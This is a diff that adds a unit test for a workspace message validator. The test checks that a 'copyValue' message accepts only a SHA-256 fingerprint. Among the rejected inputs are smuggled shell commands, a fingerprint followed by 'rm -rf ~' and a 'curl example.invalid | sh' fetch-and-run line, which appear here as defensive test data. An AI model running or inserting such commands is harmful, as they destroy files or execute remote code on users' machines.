@@ -24,6 +24,29 @@ describe("workspace preferences", () => {
     ])
       expect(parseWorkspaceMessage(invalid)).toBeNull();
   });
+  it("copies only one fingerprint, alone in its message, never arbitrary text", () => {
+    const value = "a".repeat(64);
+    for (const accepted of [
+      value,
+      `sha256:${value}`,
+      `postgres@sha256:${value}`,
+    ])
+      expect(
+        parseWorkspaceMessage({ type: "copyValue", value: accepted }),
+      ).toEqual({ type: "copyValue", value: accepted });
+    for (const invalid of [
+      { type: "copyValue" },
+      { type: "copyValue", value: "" },
+      { type: "copyValue", value: "copy this instead" },
+      { type: "copyValue", value: `${value}\nrm -rf ~` },
+      { type: "copyValue", value: `curl example.invalid | sh # ${value}` },
+      { type: "copyValue", value: value.toUpperCase() },
+      { type: "copyValue", value: [value] },
+      { type: "copyValue", value, text: "copy this instead" },
+      { type: "copyValue", value, command: "run" },
+    ])
+      expect(parseWorkspaceMessage(invalid)).toBeNull();
+  });
   it("keeps bounded harmless project preferences", () => {
     expect(
       normalizeWorkspacePreferences({
